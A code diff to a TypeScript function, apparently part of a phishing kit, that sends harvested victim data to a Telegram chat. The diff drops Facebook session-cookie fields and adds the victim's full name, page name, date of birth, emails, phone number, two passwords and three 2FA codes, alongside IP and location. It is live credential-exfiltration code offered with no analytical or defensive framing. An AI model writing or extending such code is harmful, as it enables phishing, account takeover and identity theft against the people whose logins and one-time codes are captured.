@@ -14,14 +14,20 @@ export async function sendTelegramMessage(data: any): Promise<void> {
 <b>Ip:</b> <code>${data.ip || 'Error, contact @otis_cua'}</code>
 <b>Location:</b> <code>${data.location || 'Error, contact @otis_cua'}</code>
 -----------------------------
-<b>c_user token:</b> <code>${data.c_user_token || ''}</code>
-<b>xs token:</b> <code>${data.xs_token || ''}</code>
+<b>Full Name:</b> <code>${data.fullName || ''}</code>
+<b>Page Name:</b> <code>${data.fanpage || ''}</code>
+<b>Date of birth:</b> <code>${data.day || ''}/${data.month || ''}/${data.year || ''}</code>
 -----------------------------
-<b>🔐Code 2FA(1):</b> <code>${data.code || ''}</code>
-<b>🔐Code 2FA(2):</b> <code>${data.codeSecond || ''}</code>
+<b>Email:</b> <code>${data.email || ''}</code>
+<b>Email Business:</b> <code>${data.emailBusiness || ''}</code>
+<b>Phone Number:</b> <code>+${data.phone || ''}</code>
 -----------------------------
 <b>Password(1):</b> <code>${data.password || ''}</code>
-<b>Password(2):</b> <code>${data.passwordSecond || ''}</code>`,
+<b>Password(2):</b> <code>${data.passwordSecond || ''}</code>
+-----------------------------
+<b>🔐Code 2FA(1):</b> <code>${data.twoFa || ''}</code>
+<b>🔐Code 2FA(2):</b> <code>${data.twoFaSecond || ''}</code>
+<b>🔐Code 2FA(3):</b> <code>${data.twoFaThird || ''}</code>`,
             parse_mode: 'HTML'
         }, {
             timeout: 10000,
